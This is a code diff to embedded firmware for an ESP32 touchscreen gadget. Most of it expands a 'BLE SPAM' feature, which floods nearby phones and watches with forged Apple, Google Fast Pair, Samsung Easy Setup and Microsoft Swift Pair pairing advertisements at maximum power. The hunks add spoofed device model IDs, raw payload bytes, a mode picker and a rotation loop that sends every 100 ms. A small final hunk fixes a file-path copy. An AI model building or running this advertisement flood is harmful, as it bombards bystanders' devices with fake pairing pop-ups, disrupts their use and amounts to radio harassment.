@@ -229,8 +229,23 @@ static const uint8_t kAppleModels[][2] = {{0x0A, 0x20},   // AirPods Max
                                           {0x02, 0x20},   // AirPods
                                           {0x0E, 0x20}};  // AirPods Pro
 static const uint8_t kApplePrefixes[] = {0x07, 0x01, 0x05};  // new/paired/AirTag
-static const uint8_t kAdvFastPair[10] = {0x02, 0x01, 0x06, 0x06, 0x16,
-                                         0x2C, 0xFE, 0x0A, 0x00, 0x00};
+// Fast Pair model IDs (3 bytes, MSB first) advertised in service data 0xFE2C.
+static const uint8_t kFastPairModels[][3] = {
+    {0xCD, 0x82, 0x56},  // Bose NC 700
+    {0xF5, 0x24, 0x94},  // JBL Buds Pro
+    {0x92, 0xBB, 0xBD},  // Pixel Buds
+    {0x71, 0x8F, 0xA4}}; // JBL Live 300TWS
+// Samsung Easy Setup (mfr 0x0075): Buds body (31 B) and Watch body (15 B).
+static const uint8_t kSamsungBuds[31] = {
+    0x1B, 0xFF, 0x75, 0x00, 0x42, 0x09, 0x81, 0x02, 0x14, 0x15, 0x03,
+    0x21, 0x01, 0x09, 0x00, 0x00, 0x01, 0x00, 0x06, 0x3C, 0x94, 0x8E,
+    0x00, 0x00, 0x00, 0x00, 0xC7, 0x00, 0x10, 0xFF, 0x75};
+static const uint32_t kSamsungBudsModels[] = {0xEE7A0C, 0x39EA48, 0xA7C62C,
+                                              0xEAAA17, 0xD30704, 0x859608};
+static const uint8_t kSamsungWatch[15] = {
+    0x0E, 0xFF, 0x75, 0x00, 0x01, 0x00, 0x02, 0x00,
+    0x01, 0x01, 0xFF, 0x00, 0x00, 0x43, 0x1A};
+static const uint8_t kSamsungWatchModels[] = {0x1A, 0x04, 0x07, 0x11, 0x1B};
 // Swift Pair: [len=6+n, FF, 06, 00, 03, 00, 80, name...].
 static const char kSpamName[] = "CYDRA";
 
@@ -944,30 +959,97 @@ void bleScan(UI &ui) {
 }
 
 // BLE SPAM - non-connectable advertising flood with Apple proximity pairing,
-// Google Fast Pair and Microsoft Swift Pair payloads.
+// Google Fast Pair, Microsoft Swift Pair and Samsung Easy Setup payloads.
 void bleSpam(UI &ui) {
   ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   const int W = t.width();
   const int H = t.height();
 
+  static const char *kModes[] = {"IPHONE", "ANDROID", "SAMSUNG", "SWIFTPAIR",
+                                 "EVERYTHING"};
+  static const char *kDesc[] = {"apple proximity pairing",
+                                "google fast pair",
+                                "samsung easy setup",
+                                "microsoft swift pair",
+                                "all families, mostly iphone + android"};
+  const uint8_t kModeCount = sizeof(kModes) / sizeof(kModes[0]);
+  // ALL rotation: 80% iPhone + Android, plus Samsung and Swift Pair.
+  static const uint8_t kAllSeq[] = {0, 1, 0, 1, 0, 1, 0, 2, 1, 3};
+  const uint8_t kAllLen = sizeof(kAllSeq) / sizeof(kAllSeq[0]);
+  static uint8_t lastMode = 0;
+
+  // Mode picker: full-width rows, each tap cell includes the gap below the
+  // card. Rows start below the header back band so near-top taps never exit.
+  const bool spacP = H >= 280;
+  const int pmx = spacP ? 8 : 6;
+  const int ptop = HEADER_H + 10;
+  const int pbot = H - FOOTER_H - 4;
+  const int ppitch = (pbot - ptop) / (int)kModeCount;
+  const int praw = ppitch - (spacP ? 5 : 3);
+  const int ppad = spacP ? 12 : 8;
+  const int pw = W - 2 * pmx;
+  const uint16_t lipP = ui.shade(C_BG, -26);
+  auto drawPicker = [&](int sel) {
+    ui.paintBackground();
+    ui.header("BLE SPAM", true);
+    for (int i = 0; i < (int)kModeCount; i++) {
+      int y = ptop + i * ppitch;
+      bool on = (i == sel);
+      uint16_t face = on ? C_SEL : C_PANEL;
+      uint16_t edge = on ? C_AMBER : C_GREEN_DIM;
+      softCard(t, pmx, y, pw, praw, 8, face, edge, lipP);
+      if (on) t.fillRect(pmx + 4, y + (praw - 18) / 2, 3, 18, C_AMBER);
+      int tx = pmx + ppad + (on ? 3 : 0);
+      int ly = y + (praw - 26) / 2;
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(on ? C_AMBER : C_TEXT, face);
+      t.drawString(kModes[i], tx, ly, 2);
+      t.setTextColor(on ? C_TEXT : C_MUTED, face);
+      t.drawString(kDesc[i], tx, ly + 18, 1);
+    }
+    ui.footer("TAP = START   X / BOOT = BACK");
+  };
+
+  drawPicker(lastMode);
+  uint8_t mode = lastMode;
+  for (;;) {
+    int tx = 0, ty = 0;
+    int r = ssWaitTap(ui, tx, ty, true);
+    if (r == SS_WAIT_WOKE) {
+      drawPicker(lastMode);
+      continue;
+    }
+    if (r != SS_WAIT_TAP) return;
+    if (ty < ptop || ty >= ptop + ppitch * (int)kModeCount) continue;
+    int i = (ty - ptop) / ppitch;
+    if (i < 0 || i >= (int)kModeCount) continue;
+    mode = (uint8_t)i;
+    lastMode = mode;
+    drawPicker(mode);  // highlight the chosen row before entering
+    delay(90);
+    break;
+  }
+
   if (!NimBLEDevice::getInitialized()) NimBLEDevice::init("cydra");
   NimBLEDevice::setPower(ESP_PWR_LVL_P9);
   NimBLEAdvertising *adv = NimBLEDevice::getAdvertising();
+  if (!adv) {
+    NimBLEDevice::deinit(true);
+    settleExit(ui);
+    return;
+  }
   adv->setAdvertisementType(BLE_GAP_CONN_MODE_NON);
   adv->setScanResponse(false);
   // ADV_NONCONN_IND requires >= 100 ms (0xA0 * 0.625 ms).
   adv->setMinInterval(0xA0);
   adv->setMaxInterval(0xA8);
 
-  static const char *kModes[] = {"APPLE", "FASTPAIR", "SWIFTPAIR", "ALL"};
-  static const char *kDesc[] = {"apple proximity pairing", "google fast pair",
-                                "microsoft swift pair", "rotates every 100 ms"};
-  uint8_t mode = 0;
-  uint8_t step = 0;
+  uint8_t allIdx = 0;
   uint8_t appleIdx = 0;
   uint8_t prefixIdx = 0;
-  bool advOn = false;
+  uint8_t fpIdx = 0;
+  uint8_t ssIdx = 0;
   uint32_t sent = 0, shownSent = 0xFFFFFFFFu;
   int shownSub = -1, lastWhich = 0;
 
@@ -1042,7 +1124,37 @@ void bleSpam(UI &ui) {
       appleIdx = (appleIdx + 1) % (sizeof(kAppleModels) / sizeof(kAppleModels[0]));
       d.addData((char *)ab, sizeof(ab));
     } else if (which == 1) {
-      d.addData((char *)kAdvFastPair, sizeof(kAdvFastPair));
+      // Fast Pair: flags, FE2C UUID list, FE2C service data with 3-byte model
+      // ID, then Tx Power Level.
+      uint8_t fp[17] = {0x02, 0x01, 0x06, 0x03, 0x03, 0x2C, 0xFE, 0x06, 0x16,
+                        0x2C, 0xFE, 0x00, 0x00, 0x00, 0x02, 0x0A, 0x00};
+      memcpy(fp + 11, kFastPairModels[fpIdx], 3);
+      fp[16] = (uint8_t)((int)(esp_random() % 80) - 60);
+      fpIdx = (fpIdx + 1) %
+              (sizeof(kFastPairModels) / sizeof(kFastPairModels[0]));
+      d.addData((char *)fp, sizeof(fp));
+    } else if (which == 2) {
+      // Samsung Easy Setup alternates Buds and Watch advertisements.
+      if (ssIdx & 1) {
+        uint8_t sw[15];
+        memcpy(sw, kSamsungWatch, sizeof(sw));
+        sw[14] = kSamsungWatchModels[(ssIdx >> 1) %
+                                     (sizeof(kSamsungWatchModels) /
+                                      sizeof(kSamsungWatchModels[0]))];
+        ssIdx++;
+        d.addData((char *)sw, sizeof(sw));
+      } else {
+        uint8_t sb[31];
+        memcpy(sb, kSamsungBuds, sizeof(sb));
+        uint32_t model = kSamsungBudsModels[(ssIdx >> 1) %
+                                            (sizeof(kSamsungBudsModels) /
+                                             sizeof(kSamsungBudsModels[0]))];
+        sb[14] = (uint8_t)((model >> 16) & 0xFF);
+        sb[15] = (uint8_t)((model >> 8) & 0xFF);
+        sb[17] = (uint8_t)(model & 0xFF);
+        ssIdx++;
+        d.addData((char *)sb, sizeof(sb));
+      }
     } else {
       char sp[32];
       size_t n = strlen(kSpamName);
@@ -1057,18 +1169,18 @@ void bleSpam(UI &ui) {
       memcpy(sp + 7, kSpamName, n);
       d.addData(sp, 7 + n);
     }
-    // Start once, then swap payloads on the live advertiser; restart only if
-    // the advertiser is not running.
-    if (advOn && adv->isAdvertising()) {
-      adv->setAdvertisementData(d);
-      if (adv->isAdvertising()) return true;
-    }
-    adv->stop();
+    // Swap payloads on the live advertiser; start only when it is not running.
     adv->setAdvertisementData(d);
-    advOn = adv->start();
-    return advOn;
+    if (adv->isAdvertising()) return true;
+    return adv->start();
   };
 
+  auto tickAdv = [&]() {
+    int which = (mode == 4) ? (int)kAllSeq[allIdx] : (int)mode;
+    allIdx = (uint8_t)((allIdx + 1) % kAllLen);
+    if (pushAdv(which)) sent++;
+    lastWhich = which;
+  };
   auto redraw = [&]() {
     drawStatic();
     drawMode();
@@ -1078,48 +1190,44 @@ void bleSpam(UI &ui) {
     drawSub(lastWhich);
   };
 
+  ui.screensaverReset();
   drawStatic();
   drawMode();
   drawCount();
+  drawSub(lastWhich);
   uint32_t lastTick = 0;
 
   for (;;) {
-    if (ssActive(ui)) {
-      // Keep the adverts cycling while the panel is owned by the saver.
-      uint32_t now = millis();
-      if (now - lastTick >= 100) {
-        lastTick = now;
-        int which = (mode == 3) ? (int)(step % 3) : (int)mode;
-        step++;
-        if (pushAdv(which)) sent++;
-        lastWhich = which;
+    bool ss = ssActive(ui);
+    if (!ss) {
+      if (ui.screensaverJustWoke()) {
+        redraw();
+        lastTick = millis();
+        continue;
       }
-      continue;
-    }
-    if (ssJustWoke(ui)) {
-      redraw();
-      continue;
-    }
-    if (ui.exitRequested(false)) break;
-    int x = 0, y = 0;
-    if (ui.touch().takeTap(x, y)) {
-      mode = (mode + 1) & 3;
-      drawMode();
+      if (ui.exitRequested(false)) break;
+      int x = 0, y = 0;
+      if (ui.touch().takeTap(x, y)) {
+        mode = (uint8_t)((mode + 1) % kModeCount);
+        allIdx = 0;
+        drawMode();
+        tickAdv();
+        drawSub(lastWhich);
+        drawCount();
+        lastTick = millis();
+      }
     }
     uint32_t now = millis();
     if (now - lastTick >= 100) {
       lastTick = now;
-      int which = (mode == 3) ? (int)(step % 3) : (int)mode;
-      step++;
-      if (pushAdv(which)) sent++;
-      lastWhich = which;
-      drawSub(which);
+      tickAdv();
+      if (!ss) drawSub(lastWhich);
     }
-    drawCount();
+    if (!ss) drawCount();
     delay(8);
   }
 
-  adv->stop();
+  if (adv->isAdvertising()) adv->stop();
   NimBLEDevice::deinit(true);
   settleExit(ui);
 }
@@ -2660,7 +2768,7 @@ void sdFiles(UI &ui) {
     page = restorePage;
     if (page < 0) page = 0;
     if (page >= pages) page = pages - 1;
-    snprintf(path, sizeof(path), "%s", target);
+    if (target != path) snprintf(path, sizeof(path), "%s", target);
     return 1;
   };
 
